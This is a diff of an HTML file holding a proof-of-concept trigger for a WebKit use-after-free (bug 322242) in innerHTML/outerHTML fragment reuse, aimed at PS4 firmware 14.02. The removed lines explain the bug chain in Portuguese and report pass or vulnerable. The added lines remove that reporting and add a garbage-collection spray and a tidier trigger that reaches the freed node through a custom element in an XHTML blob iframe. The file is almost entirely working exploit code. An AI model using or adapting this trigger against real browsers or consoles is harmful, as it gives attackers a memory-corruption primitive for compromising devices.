@@ -1,100 +1,121 @@
 <!DOCTYPE html>
-<!--
-  WebKit Bug 322242 — Minimal PoC
-  Use-after-free: Reused innerHTML/outerHTML DocumentFragment
-
-  Affected : PS4 FW 14.02 / AppleWebKit 605.1.15
-  Reference: bugs.webkit.org/show_bug.cgi?id=322242 | rdar://183463022
-  Vuln file: Source/WebCore/editing/markup.cpp — createFragmentForMarkup()
-
-  Vulnerable line (markup.cpp:1358):
-    auto fragment = mode == DocumentFragmentMode::New
-        ? DocumentFragment::create(document.get())
-        : document->documentFragmentForInnerOuterHTML();  // reusa para XML = bug
-
-  UAF chain:
-    [1] outerHTML setter → createFragmentForMarkup(ReuseForInnerOuterHTML)
-        → documentFragmentForInnerOuterHTML() retorna shared fragment
-    [2] XML parser cria <x-e> → constructor: this.after(parent.parentDonor)
-        → parentDonor (cross-document) inserido no shared fragment
-    [3] trailing "<" → XML SyntaxError → setOuterHTML aborta sem inserir no doc
-    [4] cleanup.innerHTML → createFragmentForMarkup(ReuseForInnerOuterHTML)
-        → MESMO shared fragment retornado
-    [5] removeAllChildrenWithScriptAssertion() skip de removingSteps (otimizacao)
-        → parentDonor.m_shadowIncludingRoot = ponteiro stale
-    [6] UAF → CRASH
--->
 <html>
 <head>
 <meta charset="utf-8">
-<title>WebKit 322242 PoC</title>
+<title>WebKit 322242</title>
 </head>
 <body>
-<p id="s">trigger em andamento...</p>
 <script>
+(function () {
+'use strict';
 
-/* no externo inserido no shared fragment pelo constructor do custom element */
+function gc() {
+    function gcRec(n) {
+        if (n < 1)
+            return {};
+        var temp = {i: "ab" + i + (i / 100000)};
+        temp += "foo";
+        gcRec(n - 1);
+    }
+    for (var i = 0; i < 10000; i++)
+        gcRec(10);
+}
+
 window.parentDonor = document.createElement('input');
 window.parentDonor.type = 'radio';
 window.parentDonor.name = 'g';
 
-/*
- * childReady() — alcancado apenas se nao houver crash
- * Verifica o UAF latente: m_shadowIncludingRoot stale aponta para o fragment
- * reusado → getRootNode() retorna DocumentFragment em vez de Element
- */
 window.childReady = function () {
-    var node = window.parentDonor;
-    document.adoptNode(node);
-    var w = document.createTreeWalker(node);
+    var escaped = window.parentDonor;
+    if (!escaped) return;
+
+    document.adoptNode(escaped);
+
+    var walker = document.createTreeWalker(escaped);
+    if (!walker) return;
+
     window.parentDonor = null;
-    document.querySelector('iframe').remove();
-    /* pressao de memoria para forcar GC */
-    (function () { var a = []; for (var i = 0; i < 80000; i++) a.push({ i: i }); }());
+
+    var fr = document.querySelector('iframe');
+    if (fr) fr.remove();
+
+    gc();
+
     setTimeout(function () {
-        /* 1 = ELEMENT_NODE (fix ativo) | 11 = DOCUMENT_FRAGMENT_NODE (UAF/stale) */
-        var t = w.currentNode.getRootNode({ composed: true }).nodeType;
-        document.getElementById('s').textContent =
-            t === 1 ? 'PASS — fix ativo' : '*** VULN — m_shadowIncludingRoot stale (type=' + t + ') ***';
+        var rootNode = walker.currentNode.getRootNode({ composed: true });
+        var nodeType = rootNode.nodeType;
     }, 0);
 };
 
-/*
- * iframe carregado como application/xhtml+xml ativa o XMLDocumentParser
- * que nao tem a guarda parseAsHTML do fix — reutiliza o shared fragment
- */
-var xhtml = [
-  '<?xml version="1.0"?>',
-  '<html xmlns="http://www.w3.org/1999/xhtml">',
-  '<head><meta charset="utf-8"/></head>',
-  '<body>',
-  '<div id="v"></div>',
-  '<div id="c"></div>',
-  '<script><![CDATA[',
-  '(function () {',
-  /* [2] constructor insere parentDonor (HTML doc) no shared fragment (XHTML doc) */
-  '  class XE extends HTMLElement {',
-  '    constructor() { super(); this.after(parent.parentDonor); }',
-  '  }',
-  '  customElements.define("x-e", XE);',
-  /* [3] outerHTML: parseXML() com trailing "<" → SyntaxError apos constructor */
-  '  try {',
-  '    document.getElementById("v").outerHTML = "<x-e></x-e><";',
-  '  } catch (e) {}',
-  /* [4-5] innerHTML reusa o mesmo shared fragment → removeAllChildrenWithScriptAssertion */
-  '  document.getElementById("c").innerHTML =',
-  '    \'<span xmlns="http://www.w3.org/1999/xhtml">x<\\/span>\';',
-  '  parent.childReady();',
-  '})();',
-  ']]><' + '/script>',
-  '</body>',
-  '</html>'
+var src = [
+'<?xml version="1.0"?>',
+'<html xmlns="http://www.w3.org/1999/xhtml">',
+'<head><meta charset="utf-8"/></head>',
+'<body>',
+'<div id="victim"></div>',
+'<div id="cleanup"></div>',
+'<script><![CDATA[',
+'(function () {',
+'    function L(m) {}',
+'',
+'    var pd;',
+'    try {',
+'        pd = parent.parentDonor;',
+'    } catch (e) {',
+'        L("BLOQUEIO cross-frame: " + e);',
+'        return;',
+'    }',
+'',
+'    if (typeof customElements === "undefined") {',
+'        L("BLOQUEIO: customElements indefinido no iframe XHTML");',
+'        return;',
+'    }',
+'',
+'    var constructorFired = false;',
+'    var afterSuccess = false;',
+'',
+'    class XFragmentEscape extends HTMLElement {',
+'        constructor() {',
+'            super();',
+'            constructorFired = true;',
+'            try {',
+'                this.after(parent.parentDonor);',
+'                afterSuccess = true;',
+'            } catch (e) {',
+'                L("  this.after(parentDonor) FALHOU: " + e);',
+'            }',
+'        }',
+'    }',
+'    customElements.define("x-fragment-escape", XFragmentEscape);',
+'',
+'    try {',
+'        document.getElementById("victim").outerHTML =',
+'            "<x-fragment-escape></x-fragment-escape><";',
+'    } catch (e) {',
+'        L("outerHTML lancou: " + e.name + " — " + e.message);',
+'    }',
+'',
+'    if (!constructorFired || !afterSuccess) return;',
+'',
+'    L("cleanup.innerHTML (reutiliza fragment)...");',
+'    document.getElementById("cleanup").innerHTML =',
+'        \'<span xmlns="http://www.w3.org/1999/xhtml">cleanup<\\/span>\';',
+'    L("cleanup.innerHTML: OK");',
+'',
+'    L("-> chamando parent.childReady()");',
+'    parent.childReady();',
+'})();',
+']]><' + '/script>',
+'</body>',
+'</html>'
 ].join('\n');
 
-var f = document.createElement('iframe');
-f.src = URL.createObjectURL(new Blob([xhtml], { type: 'application/xhtml+xml' }));
-document.body.appendChild(f);
+var blobURL = URL.createObjectURL(new Blob([src], { type: 'application/xhtml+xml' }));
 
+var frame = document.createElement('iframe');
+frame.src = blobURL;
+document.body.appendChild(frame);
+})();
 </script>
 </body>
 </html>
